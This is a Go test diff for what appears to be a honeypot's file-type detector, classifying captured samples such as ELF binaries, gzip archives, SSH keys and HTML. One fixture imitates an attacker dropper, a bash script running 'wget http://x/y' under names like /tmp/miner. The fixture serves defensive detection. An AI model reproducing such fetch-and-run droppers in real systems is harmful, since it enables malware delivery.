@@ -178,11 +178,54 @@ func TestShipperSyncsSessionsAuthAndVerdicts(t *testing.T) {
 	if got.SID != "sess-1" || got.Sensor != "sensor-a" || len(got.Events) != 1 || len(got.AuthAttempts) != 2 || len(got.SSHRequests) != 1 || len(got.Samples) != 1 {
 		t.Fatalf("unexpected session bundle: %+v", got)
 	}
+	if got.Samples[0].FileType == "" {
+		t.Fatalf("expected detected FileType on uploaded sample, got empty")
+	}
 	if len(batches) != 1 || len(batches[0].Attempts) != 2 {
 		t.Fatalf("expected 1 auth batch with 2 attempts, got %+v", batches)
 	}
 	if len(verdicts) != 1 || verdicts[0].Verdict == "" {
 		t.Fatalf("expected 1 verdict update, got %+v", verdicts)
+	}
+}
+
+func TestDetectFileType(t *testing.T) {
+	// Minimal 20-byte ELF header helper: class (1=32,2=64), data (1=LE,2=BE), type, machine.
+	elfHdr := func(class, endian byte, eType, eMachine uint16) []byte {
+		b := make([]byte, 24)
+		copy(b, "\x7fELF")
+		b[4] = class
+		b[5] = endian
+		if endian == 1 {
+			b[16], b[17] = byte(eType), byte(eType>>8)
+			b[18], b[19] = byte(eMachine), byte(eMachine>>8)
+		} else {
+			b[16], b[17] = byte(eType>>8), byte(eType)
+			b[18], b[19] = byte(eMachine>>8), byte(eMachine)
+		}
+		return b
+	}
+
+	cases := []struct {
+		name     string
+		filename string
+		data     []byte
+		want     string
+	}{
+		{"elf x86_64", "/tmp/.x", elfHdr(2, 1, 2, 62), "ELF 64-bit x86_64"},
+		{"elf sparc64", "/tmp/bin", elfHdr(2, 2, 2, 43), "ELF 64-bit SPARC"},
+		{"elf riscv64", "/tmp/rv", elfHdr(2, 1, 3, 243), "ELF 64-bit RISC-V"},
+		{"gzip", "/tmp/drop.tar.gz", []byte{0x1f, 0x8b, 0x08, 0x00}, "gzip compressed data"},
+		{"bash script", "/tmp/run.sh", []byte("#!/bin/bash\nwget http://x/y\n"), "Bash script"},
+		{"html 404", "/tmp/miner", []byte("<!DOCTYPE html><html><title>404 Not Found</title></html>"), "HTML document"},
+		{"ssh pubkey", "authorized_keys", []byte("ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI test@host\n"), "SSH public key"},
+		{"empty", "/tmp/empty", nil, "empty"},
+	}
+
+	for _, tc := range cases {
+		if got := DetectFileType(tc.filename, tc.data); got != tc.want {
+			t.Errorf("%s: DetectFileType = %q, want %q", tc.name, got, tc.want)
+		}
 	}
 }
 
